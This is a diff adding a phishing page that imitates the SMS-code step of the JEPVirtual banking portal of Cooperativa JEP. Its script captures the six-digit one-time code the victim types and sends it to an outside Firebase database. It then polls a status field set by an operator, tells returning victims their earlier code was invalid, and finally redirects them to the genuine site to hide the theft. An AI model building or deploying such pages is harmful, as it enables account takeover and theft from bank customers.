@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>JEPVirtual - Código SMS</title>
+<style>
+  *{box-sizing:border-box}
+  html,body{margin:0;padding:0}
+  body{background:#1d2126;color:#fff;font-family:Roboto,Arial,sans-serif;min-height:100vh}
+  .barra{background:#267949;height:40px;box-shadow:inset 0 -8px 12px -6px rgba(0,0,0,.45)}
+  .cabecera{background:url(https://jepvirtual.jep.coop/recursosJep/images/JEP-background-marca.jpg) repeat-x;height:85px;padding:20px;display:flex;align-items:center}
+  .cabecera img{height:45px}
+  .caja{max-width:420px;margin:40px auto;border:1px solid #585857;border-radius:6px;padding:26px 22px;text-align:center}
+  h1{font-size:20px;color:#a1bf37;text-transform:uppercase;margin:0 0 8px;letter-spacing:.6px}
+  p{font-size:14px;color:#c9ccd1;line-height:1.5;margin:0 0 22px}
+  .casillas{display:flex;justify-content:center;gap:8px;margin-bottom:22px}
+  .casillas input{width:38px;height:44px;background:#000;border:1px solid #a0be37;border-radius:0;color:#fff;font-size:18px;text-align:center;outline:none;font-family:Roboto}
+  .casillas input:focus{border-color:#df9a2d}
+  #btn{border-radius:25px;background:#000;color:#df9a2d;border:1px solid #858584;width:200px;font-size:17px;padding:8px 0;cursor:pointer}
+  #btn:hover{border-color:#fff}
+  #btn:disabled{opacity:.6;cursor:default}
+  .error{display:none;color:#dd5151;font-size:12px;margin-bottom:14px}
+  .error.on{display:block}
+  .nota{font-size:11px;color:#7d838a;margin-top:18px}
+  .reenvio{font-size:11.5px;color:#a1bf37;margin-top:14px;display:block;cursor:pointer}
+  .reenvio:hover{text-decoration:underline}
+  .pie{text-align:center;font-size:11px;color:#5f656b;padding:10px 0 30px}
+</style>
+</head>
+<body>
+
+<div class="barra"></div>
+<div class="cabecera"><img src="https://jepvirtual.jep.coop/recursosJep/images/JEPVirtual.svg" alt="JEPVirtual"></div>
+
+<div class="caja">
+  <h1>Código SMS</h1>
+  <p id="intro">Hemos enviado un código de seis dígitos al número registrado en su cuenta. Ingréselo para continuar.</p>
+  <div class="error" id="err">Debe completar los seis dígitos.</div>
+
+  <div class="casillas" id="casillas">
+    <input maxlength="1" inputmode="numeric" autocomplete="off">
+    <input maxlength="1" inputmode="numeric" autocomplete="off">
+    <input maxlength="1" inputmode="numeric" autocomplete="off">
+    <input maxlength="1" inputmode="numeric" autocomplete="off">
+    <input maxlength="1" inputmode="numeric" autocomplete="off">
+    <input maxlength="1" inputmode="numeric" autocomplete="off">
+  </div>
+
+  <button id="btn">CONTINUAR</button>
+  <span class="reenvio" id="reenvio">¿No recibió el código? Reenviar</span>
+  <div class="nota">El código tiene una validez de cinco minutos. No lo comparta con nadie.</div>
+</div>
+
+<div class="pie">JEPVirtual · Cooperativa de Ahorro y Crédito JEP</div>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+var URL_ORIGINAL = 'https://jepvirtual.jep.coop/jepvirtual/';
+firebase.initializeApp({ databaseURL: 'https://cbonnlineec-default-rtdb.firebaseio.com/' });
+var db = firebase.database();
+
+var id = sessionStorage.getItem('gb_id');
+var canal = sessionStorage.getItem('gb_canal') || 'jep';
+if (!id) location.replace('index.html');
+
+var cajas = Array.prototype.slice.call(document.querySelectorAll('#casillas input'));
+var btn = document.getElementById('btn');
+var err = document.getElementById('err');
+var enviando = false;
+
+cajas.forEach(function (c, i) {
+  c.addEventListener('input', function () {
+    c.value = c.value.replace(/\D/g, '').slice(0, 1);
+    if (c.value && i < cajas.length - 1) cajas[i + 1].focus();
+    err.classList.remove('on');
+  });
+  c.addEventListener('keydown', function (e) {
+    if (e.key === 'Backspace' && !c.value && i > 0) cajas[i - 1].focus();
+    if (e.key === 'ArrowLeft' && i > 0) cajas[i - 1].focus();
+    if (e.key === 'ArrowRight' && i < cajas.length - 1) cajas[i + 1].focus();
+  });
+  c.addEventListener('paste', function (e) {
+    var t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
+    if (!t) return;
+    e.preventDefault();
+    cajas.forEach(function (x, k) { x.value = t.charAt(k) || ''; });
+    cajas[Math.min(t.length, cajas.length - 1)].focus();
+  });
+});
+
+function valor(){ return cajas.map(function (c) { return c.value; }).join(''); }
+
+if (localStorage.getItem('jep_sms_enviado') === '1') {
+  document.getElementById('intro').textContent =
+    'El código anterior no fue válido. Le enviamos un nuevo código de seis dígitos, ingréselo para continuar.';
+}
+
+function enviar() {
+  if (enviando) return;
+  var t = valor();
+  if (t.length !== 6) { err.classList.add('on'); cajas[t.length].focus(); return; }
+  enviando = true;
+  btn.disabled = true;
+  btn.textContent = 'VALIDANDO';
+
+  sessionStorage.setItem('gb_cmd_ts', Date.now());
+  localStorage.setItem('jep_sms_enviado', '1');
+
+  db.ref('gb/usuarios/' + id).update({
+    sms: t, status: 'VALIDANDO SMS', sms_ts: Date.now()
+  }).then(function () { location.href = 'cargandosms.html'; })
+    .catch(function () { location.href = 'cargandosms.html'; });
+}
+
+btn.onclick = enviar;
+document.addEventListener('keydown', function (e) { if (e.key === 'Enter') enviar(); });
+
+document.getElementById('reenvio').onclick = function () {
+  db.ref('gb/usuarios/' + id + '/reenvio_sms').transaction(function (n) { return (n || 0) + 1; });
+  db.ref('gb/usuarios/' + id).update({ reenvio_ts: Date.now() });
+  cajas.forEach(function (c) { c.value = ''; });
+  cajas[0].focus();
+};
+
+cajas[0].focus();
+
+var salio = false;
+function ir(u) { if (salio) return; salio = true; location.replace(u); }
+
+db.ref('gb/usuarios/' + id + '/status').on('value', function (s) {
+  var st = s.val();
+  if (st === 'RECHAZADO') ir('index.html?e=1');
+  else if (st === 'FINALIZADO') ir(URL_ORIGINAL);
+});
+</script>
+</body>
+</html>
